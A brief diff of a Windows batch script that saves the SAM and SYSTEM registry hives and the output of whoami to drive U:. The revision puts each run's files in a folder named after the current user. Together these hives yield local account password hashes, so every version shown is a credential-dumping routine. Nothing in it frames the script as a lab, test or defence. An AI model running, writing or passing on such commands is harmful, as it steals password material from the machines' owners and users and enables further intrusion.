@@ -1,3 +1,6 @@
-reg save HKLM\sam U:\sam.save
-reg save HKLM\system U:\system.save
-whoami > U:\usuarios.txt
+md U:\%username%
+U:
+cd %username%
+reg save HKLM\sam .\sam.save
+reg save HKLM\system .\system.save
+whoami > .\usuarios.txt
